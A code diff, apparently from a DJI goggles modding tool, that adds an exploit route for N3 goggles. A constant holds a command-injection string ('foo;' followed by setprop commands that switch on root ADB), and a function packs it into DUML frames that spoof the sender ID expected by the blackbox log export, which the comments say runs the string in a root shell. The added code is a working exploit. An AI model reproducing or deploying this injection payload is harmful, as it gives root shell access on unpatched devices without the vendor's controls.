@@ -76,3 +76,24 @@ export function enablePlan(adbCmd = 0x64): { handshake: Uint8Array[]; enable: Ui
   const enable = pack({ sender: PC, receiver: 0x1b, seq: 10001, flags: 0x40, cmdset: 0x07, cmd: adbCmd, payload: u8(0x01) });
   return { handshake: hs, enable };
 }
+
+// The G3 route above does nothing on an N3. There, on firmware 01.00.0900, the stock log export
+// of dji_blackbox (module 0x5d, answers sender 0x0a only) copies its client string unquoted into
+// a root shell command (CVE-2026-133716; LAP87/OpenDJI tools/duml/exp_blackbox_rce.py). The
+// string starts with "foo;": what the export greps for, so it matches nothing by itself.
+// What follows switches ADB on until the next restart, the same as OpenDJI's /data/dji/usb_adb.sh
+// does, without staging a script on the goggles. Nothing is written.
+const N3_ADB = "foo;setprop service.adb.root 1;setprop sys.usb.config none;sleep 1;setprop sys.usb.config rndis,mass_storage,bulk,acm,adb";
+
+/** The N3 route: `probe` only asks whether the export answers (it did, and found nothing: e8;
+ *  later N3 firmware has it refuse this string), `enable` has it switch ADB on. Payload
+ *  01 02 00 <len> <client string> 00. */
+export function blackboxPlan(): { probe: Uint8Array; enable: Uint8Array } {
+  const frame = (seq: number, s: string) => {
+    const b = Array.from(s, (c) => c.charCodeAt(0));
+    if (b.length > 254) throw new Error("log export client string too long");
+    return pack({ sender: 0x0a, receiver: 0x5d, seq, flags: 0x40, cmdset: 0x19, cmd: 0x31,
+      payload: u8(0x01, 0x02, 0x00, b.length, ...b, 0x00) });
+  };
+  return { probe: frame(0xe000, "foo"), enable: frame(0xe001, N3_ADB) };
+}
